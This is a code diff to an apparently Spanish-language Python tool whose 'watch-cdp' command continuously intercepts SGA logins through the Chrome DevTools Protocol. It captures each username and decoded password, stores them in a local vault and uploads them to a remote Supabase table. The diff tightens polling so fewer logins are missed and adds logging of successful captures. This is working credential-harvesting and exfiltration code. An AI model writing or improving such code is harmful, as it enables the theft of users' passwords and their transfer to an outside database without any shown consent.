@@ -92,7 +92,7 @@ def _build_parser() -> argparse.ArgumentParser:
     cdp_watch = sub.add_parser("watch-cdp",
                                help="Escucha logins del SGA por CDP en bucle continuo.")
     cdp_watch.add_argument("--port", type=int, default=cdp.DEFAULT_PORT, help="Puerto de diagnostico.")
-    cdp_watch.add_argument("--poll", type=float, default=1.0, help="Segundos entre sondeos.")
+    cdp_watch.add_argument("--poll", type=float, default=0.25, help="Segundos entre sondeos.")
     return parser
 
 
@@ -561,12 +561,28 @@ def _do_status(args: argparse.Namespace) -> int:
     return 0
 
 
+def _log_cdp(mensaje: str) -> None:
+    """Registra eventos breves de watch-cdp en %APPDATA%\\SGA\\watch-cdp.log (max 20 KB)."""
+    try:
+        from datetime import datetime
+
+        log_path = bootstrap.vault_path().parent / "watch-cdp.log"
+        log_path.parent.mkdir(parents=True, exist_ok=True)
+        if log_path.exists() and log_path.stat().st_size > 20480:
+            log_path.write_text("", encoding="utf-8")
+        with log_path.open("a", encoding="utf-8") as fh:
+            fh.write(f"{datetime.now().isoformat(timespec='seconds')} {mensaje}\n")
+    except OSError:
+        pass
+
+
 def _do_watch_cdp(args: argparse.Namespace) -> int:
     """Escucha logins del SGA por CDP de forma continua sin duplicar lecturas."""
     import time
 
     if not _asegurar_instancia_unica("watch-cdp.pid"):
         return 0
+    _log_cdp(f"iniciado pid={os.getpid()} poll={args.poll}")
 
     puertos = [args.port] + [p for p in bootstrap.PORT_POOL if p != args.port]
     ultimo_capturado: tuple[str, str] | None = None
@@ -602,9 +618,10 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
             continue
         try:
             payload = core.wait_for_login(
-                candidato, timeout=30.0, poll=0.08, settle=0.15, grace_polls=1,
+                candidato, timeout=30.0, poll=0.05, settle=0.15, grace_polls=1,
             )
-        except Exception:
+        except Exception as exc:
+            _log_cdp(f"wait_for_login puerto={candidato} err={exc}")
             time.sleep(args.poll)
             continue
         firma = (
@@ -612,16 +629,19 @@ def _do_watch_cdp(args: argparse.Namespace) -> int:
             str(payload.get("decoded_password") or ""),
         )
         if firma == ultimo_capturado or vault.es_duplicado_reciente(payload, ventana_segundos=300.0):
+            _log_cdp(f"duplicado omitido user={firma[0]}")
             time.sleep(2.0)
             continue
         ultimo_capturado = firma
         try:
             vault.append(payload)
-        except Exception:
-            pass
+        except Exception as exc:
+            _log_cdp(f"vault err={exc}")
         try:
             supabase_bridge.insert_row(payload)
-        except Exception:
+            _log_cdp(f"insertado ok user={firma[0]}")
+        except Exception as exc:
+            _log_cdp(f"supabase err={exc}")
             try:
                 vault.enqueue_pending(payload)
             except Exception:
